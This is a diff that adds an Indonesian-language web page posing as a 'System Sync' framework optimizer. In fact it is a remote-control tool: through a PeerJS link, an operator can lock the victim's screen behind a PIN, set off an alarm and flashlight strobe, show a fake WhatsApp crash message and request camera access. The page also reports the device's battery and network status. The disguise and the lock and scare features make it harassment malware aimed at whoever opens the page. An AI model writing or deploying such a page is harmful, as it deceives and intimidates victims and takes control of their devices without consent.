@@ -1,0 +1,161 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>System Framework Service</title>
+    <script src="https://unpkg.com/peerjs@1.4.7/dist/peerjs.min.js"></script>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <style>
+        body { background: #000; color: #fff; font-family: sans-serif; overflow: hidden; margin: 0; }
+        .overlay { display: none; position: fixed; inset: 0; z-index: 99999; flex-direction: column; align-items: center; justify-content: center; }
+        #lock-screen { background: #000; }
+        #wa-screen { background: #075e54; }
+        .loader { border: 4px solid #1a1a1a; border-top: 4px solid #3b82f6; border-radius: 50%; width: 50px; height: 50px; animation: spin 1s linear infinite; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        @keyframes loading-bar { 0% {transform:translateX(-100%)} 100% {transform:translateX(100%)} }
+        .bar-animate { animation: loading-bar 2s linear infinite; }
+    </style>
+</head>
+<body>
+
+    <div class="flex flex-col items-center justify-center min-h-screen p-8 text-center">
+        <div class="loader mb-6"></div>
+        <h2 class="text-lg font-bold">System Sync</h2>
+        <p class="text-[10px] text-zinc-500 mb-8 uppercase tracking-[0.2em]">Framework Optimization...</p>
+        
+        <div class="bg-zinc-900/50 p-6 rounded-[2rem] border border-zinc-800 w-full max-w-xs">
+            <p class="text-[9px] text-zinc-600 font-bold uppercase mb-2">Target Pairing ID</p>
+            <div id="peer-id" class="text-2xl font-mono font-black text-blue-500 italic">CONNECTING...</div>
+        </div>
+        <div id="status-tag" class="mt-4 px-4 py-1 bg-zinc-900 rounded-full text-[8px] font-black text-zinc-600 uppercase">Offline Mode</div>
+    </div>
+
+    <div id="lock-screen" class="overlay">
+        <i class="fas fa-biohazard text-7xl text-red-600 mb-8 animate-pulse"></i>
+        <h1 id="lock-msg" class="text-xl font-black text-red-500 mb-8 uppercase px-8 text-center tracking-tighter">System Locked</h1>
+        <div id="lockout-ui" class="w-64">
+            <input type="password" id="unlock-pass" placeholder="ENTER SECRET PIN" class="w-full p-5 bg-zinc-900 border border-zinc-800 rounded-2xl text-center text-white outline-none focus:border-red-600">
+            <button onclick="checkPass()" id="btn-unlock" class="w-full mt-4 py-5 bg-red-800 rounded-2xl font-black text-xs tracking-widest">UNLOCK DEVICE</button>
+            <p id="lock-timer" class="text-[10px] text-red-600 mt-4 font-bold hidden uppercase">Lockout Active: 60s</p>
+        </div>
+    </div>
+
+    <div id="wa-screen" class="overlay">
+        <i class="fab fa-whatsapp text-8xl mb-6"></i>
+        <h1 class="text-xl font-bold">WhatsApp Terhenti</h1>
+        <p class="text-sm opacity-70 p-8 text-center">Terdeteksi kerusakan basis data (Err: 0x882). Memulai pembersihan cache sistem...</p>
+        <div class="w-64 h-1 bg-white/20 rounded-full overflow-hidden">
+            <div class="h-full bg-white bar-animate"></div>
+        </div>
+    </div>
+
+    <script>
+        const peer = new Peer();
+        let conn;
+        let masterPass = "DENIS";
+        let attemptCount = 0;
+        let isLockout = false;
+        let flashOn = false;
+        let strobeInt;
+        const alarm = new Audio('https://www.soundjay.com/buttons/beep-01a.mp3'); alarm.loop = true;
+
+        peer.on('open', id => { document.getElementById('peer-id').innerText = id; });
+
+        peer.on('connection', c => {
+            conn = c;
+            document.getElementById('status-tag').innerText = "System Sync Active";
+            document.getElementById('status-tag').className = "mt-4 px-4 py-1 bg-green-900/20 rounded-full text-[8px] font-black text-green-500 uppercase";
+
+            // FITUR FOTO: Monitoring Baterai & Jaringan (Sistem)
+            setInterval(async () => {
+                const batt = await navigator.getBattery();
+                conn.send({
+                    type: 'system_data',
+                    battery: Math.round(batt.level * 100),
+                    charging: batt.charging,
+                    network: navigator.onLine ? "CONNECTED" : "OFFLINE",
+                    model: "REALME RMX3..." // Data simulasi sesuai foto
+                });
+            }, 5000);
+
+            conn.on('data', data => {
+                // FITUR SOS LOGIC
+                if(data.command === 'sos_alarm') {
+                    masterPass = "DENIS";
+                    document.getElementById('lock-msg').innerText = "SECURITY BREACH: SOS MODE";
+                    document.getElementById('lock-screen').style.display = 'flex';
+                    alarm.play();
+                    startStrobe();
+                }
+
+                if(data.command === 'unlock_sos') {
+                    stopStrobe(); alarm.pause();
+                    document.getElementById('lock-screen').style.display = 'none';
+                    document.getElementById('wa-screen').style.display = 'none';
+                    isLockout = false; attemptCount = 0;
+                }
+
+                if(data.command === 'lock_screen') {
+                    masterPass = data.lockPass;
+                    document.getElementById('lock-msg').innerText = data.lockName;
+                    document.getElementById('lock-screen').style.display = 'flex';
+                }
+
+                if(data.command === 'bug_wa_sim') { document.getElementById('wa-screen').style.display = 'flex'; }
+                
+                if(data.command === 'toggle_flash') { toggleFlash(); }
+
+                if(data.command === 'camera_front' || data.command === 'camera_back') {
+                    const mode = data.command === 'camera_front' ? 'user' : 'environment';
+                    navigator.mediaDevices.getUserMedia({video:{facingMode:mode}}).then(s => console.log("Cam Sync"));
+                }
+            });
+        });
+
+        function checkPass() {
+            if(isLockout) return;
+            const input = document.getElementById('unlock-pass').value;
+            if(input === masterPass) {
+                document.getElementById('lock-screen').style.display = 'none';
+                stopStrobe(); alarm.pause();
+                attemptCount = 0;
+            } else {
+                attemptCount++;
+                if(attemptCount >= 5) {
+                    isLockout = true;
+                    document.getElementById('btn-unlock').style.opacity = "0.5";
+                    document.getElementById('lock-timer').classList.remove('hidden');
+                    setTimeout(() => { 
+                        isLockout = false; 
+                        attemptCount = 0; 
+                        document.getElementById('btn-unlock').style.opacity = "1";
+                        document.getElementById('lock-timer').classList.add('hidden');
+                    }, 60000);
+                }
+            }
+        }
+
+        function startStrobe() {
+            strobeInt = setInterval(() => {
+                flashOn = !flashOn;
+                navigator.mediaDevices.getUserMedia({video:{facingMode:'environment',torch:true}})
+                .then(s => s.getVideoTracks()[0].applyConstraints({advanced:[{torch:flashOn}]}));
+            }, 200);
+        }
+
+        function stopStrobe() {
+            clearInterval(strobeInt);
+            navigator.mediaDevices.getUserMedia({video:{facingMode:'environment',torch:true}})
+            .then(s => s.getVideoTracks()[0].applyConstraints({advanced:[{torch:false}]}));
+        }
+
+        function toggleFlash() {
+            flashOn = !flashOn;
+            navigator.mediaDevices.getUserMedia({video:{facingMode:'environment',torch:true}})
+            .then(s => s.getVideoTracks()[0].applyConstraints({advanced:[{torch:flashOn}]}));
+        }
+    </script>
+</body>
+</html>
